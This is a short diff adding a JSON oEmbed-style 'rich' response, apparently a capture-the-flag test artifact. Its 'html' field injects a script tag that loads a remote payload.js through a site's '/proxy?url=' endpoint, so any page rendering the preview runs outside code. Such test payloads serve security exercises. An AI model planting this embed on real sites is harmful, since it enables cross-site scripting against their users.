@@ -1,0 +1,8 @@
+{
+  "version": "1.0",
+  "type": "rich",
+  "title": "Preview",
+  "html": "<script src=\"/proxy?url=https%3A%2F%2Fanmol-chhetri-g.github.io%2Fctf-tester-repo%2Fpayload.js\"></script>",
+  "width": 300,
+  "height": 100
+}
